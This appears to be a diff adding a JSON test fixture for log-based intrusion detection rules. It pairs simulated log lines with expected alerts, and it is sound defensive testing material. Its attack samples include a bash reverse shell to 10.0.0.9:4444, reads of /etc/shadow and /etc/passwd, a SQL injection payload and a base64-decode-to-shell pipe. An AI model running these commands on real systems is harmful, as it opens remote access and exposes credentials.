@@ -1,0 +1,100 @@
+[
+  {
+    "rule": "DAC-001",
+    "source": "auth",
+    "line": "Failed password for root from 10.0.0.5 port 22",
+    "repeat": 10,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-002",
+    "source": "auth",
+    "line": "sudo: bob : COMMAND=/bin/bash",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-003",
+    "source": "auth",
+    "line": "useradd[991]: new user: name=backdoor, UID=1002",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-004",
+    "source": "web",
+    "line": "GET /item?id=1 UNION SELECT user,pass FROM users 200",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-005",
+    "source": "web",
+    "line": "GET /download?f=../../etc/passwd 200",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-006",
+    "source": "web",
+    "line": "GET /.env HTTP/1.1 500",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-007",
+    "source": "web",
+    "line": "GET / HTTP/1.1 200 sqlmap/1.7",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-008",
+    "source": "web",
+    "line": "GET /admin123 HTTP/1.1 404 12",
+    "repeat": 25,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-009",
+    "source": "process",
+    "line": "bash -i >& /dev/tcp/10.0.0.9/4444 0>&1",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-010",
+    "source": "process",
+    "line": "crontab -e by www-data",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-011",
+    "source": "process",
+    "line": "cat /etc/shadow",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "DAC-012",
+    "source": "process",
+    "line": "echo ZWNobyBoaQ== | base64 -d | sh",
+    "repeat": 1,
+    "expect_alert": true
+  },
+  {
+    "rule": "NONE",
+    "source": "web",
+    "line": "GET /index.html HTTP/1.1 200",
+    "repeat": 1,
+    "expect_alert": false
+  },
+  {
+    "rule": "NONE",
+    "source": "auth",
+    "line": "Accepted publickey for alice from 10.0.0.2",
+    "repeat": 1,
+    "expect_alert": false
+  }
+]
